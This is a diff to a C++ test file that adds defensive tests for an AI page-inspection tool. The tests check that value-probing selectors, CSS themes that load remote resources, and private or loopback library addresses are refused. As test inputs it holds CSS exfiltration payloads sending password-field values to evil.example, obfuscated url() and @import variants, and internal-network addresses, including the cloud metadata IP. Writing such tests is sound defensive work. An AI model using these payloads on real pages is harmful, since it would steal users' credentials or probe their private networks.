@@ -596,6 +596,67 @@ static void test_parse_key_press()
     EXPECT(!parse_key_press("Nonsense").has_value());
 }
 
+// SUPE-4: a selector that ends in a backslash is refused instead of reading forever, and what a field or meta tag holds
+// cannot be learned a character at a time from whether a selector matches.
+static void test_page_inspector_refuses_bad_and_probing_selectors()
+{
+    PageInspector inspector(LOGIN_PAGE);
+    // NB: These used to read forever; any answer will do.
+    (void)inspector.declared_style("h1\\", "");
+    (void)inspector.outline("h1\\", 1);
+    EXPECT(!inspector.outline("\\", 1).error.empty());
+    EXPECT(!inspector.outline("h1 \\", 1).error.empty());
+    EXPECT(!inspector.outline("input[value^=\"h\"]", 1).error.empty());
+    EXPECT(!inspector.declared_style("input[type=password][value*=a]", "").error.empty());
+    EXPECT(!inspector.outline("meta[content^=\"x\"]", 1).error.empty());
+    EXPECT(inspector.outline("input[value]", 1).error.empty() || inspector.outline("input[value]", 1).error.starts_with("Nothing"));
+
+    // The person's themes are listed after the page's own rules.
+    auto themed = inspector.declared_style("h1", "color", { { "theme “Dark”", "h1 { color: white }" } });
+    EXPECT(themed.text.find("theme “Dark”: h1 {\n  color: white;\n}") != std::string::npos);
+}
+
+// SUPE-4: a theme an AI keeps without asking loads nothing from the network, so it cannot carry what a page holds away.
+static void test_ai_theme_css()
+{
+    EXPECT(!why_ai_theme_css_is_refused("body { background: #111; color: #eee }").has_value());
+    EXPECT(!why_ai_theme_css_is_refused("a::before { content: \"url(http://x)\" }").has_value());
+    EXPECT(!why_ai_theme_css_is_refused("body { background: url(data:image/png;base64,AAA) }").has_value());
+    EXPECT(!why_ai_theme_css_is_refused("body { background: url(\"data:image/svg+xml,<svg/>\") }").has_value());
+    EXPECT(why_ai_theme_css_is_refused("body { background: url(http://evil.example/t) }").has_value());
+    EXPECT(why_ai_theme_css_is_refused("body { background: URL( 'https://evil.example/t' ) }").has_value());
+    EXPECT(why_ai_theme_css_is_refused("input[type=password][value^=\"s\"] { background: url(//evil.example/s) }").has_value());
+    EXPECT(why_ai_theme_css_is_refused("@import 'https://evil.example/x.css';").has_value());
+    EXPECT(why_ai_theme_css_is_refused("@IMPORT url(x.css);").has_value());
+    EXPECT(why_ai_theme_css_is_refused("body { background: image-set(\"a.png\" 1x) }").has_value());
+    EXPECT(why_ai_theme_css_is_refused("body { background: -webkit-image-set(\"a.png\" 1x) }").has_value());
+    EXPECT(why_ai_theme_css_is_refused("@font-face { font-family: x; src: url(data:font/woff2;base64,AA) }").has_value());
+    EXPECT(why_ai_theme_css_is_refused("body { background: \\75rl(http://evil.example) }").has_value());
+    EXPECT(why_ai_theme_css_is_refused("body { background: u/**/rl(http://evil.example) }").has_value());
+}
+
+// SUPE-4: libraries an AI's script asks for are read only from the public internet, so a try cannot probe the
+// person's own computer or network.
+static void test_public_web_addresses()
+{
+    EXPECT(is_public_web_address("https://cdn.jsdelivr.net/npm/x@1/x.js"));
+    EXPECT(is_public_web_address("https://example.com:8443/x.js#sha256=abc"));
+    EXPECT(!is_public_web_address("http://cdn.example.com/x.js"));
+    EXPECT(!is_public_web_address("https://localhost/x.js"));
+    EXPECT(!is_public_web_address("https://router.local/x"));
+    EXPECT(!is_public_web_address("https://intranet/x"));
+    EXPECT(!is_public_web_address("https://127.0.0.1/x"));
+    EXPECT(!is_public_web_address("https://10.0.0.5/x"));
+    EXPECT(!is_public_web_address("https://192.168.1.1:8080/x"));
+    EXPECT(!is_public_web_address("https://172.20.0.1/x"));
+    EXPECT(!is_public_web_address("https://169.254.169.254/latest"));
+    EXPECT(!is_public_web_address("https://[::1]/x"));
+    EXPECT(!is_public_web_address("https://0x7f000001/x"));
+    EXPECT(!is_public_web_address("https://2130706433/x"));
+    EXPECT(!is_public_web_address("https://user@localhost/x"));
+    EXPECT(is_public_web_address("https://8.8.8.8/x"));
+}
+
 int main()
 {
     test_addresses();
@@ -618,6 +679,9 @@ int main()
     test_identify_app();
     test_snapshot_survives_deep_and_looping_trees();
     test_parse_key_press();
+    test_page_inspector_refuses_bad_and_probing_selectors();
+    test_ai_theme_css();
+    test_public_web_addresses();
     std::puts("TestAi: all passed");
     return 0;
 }
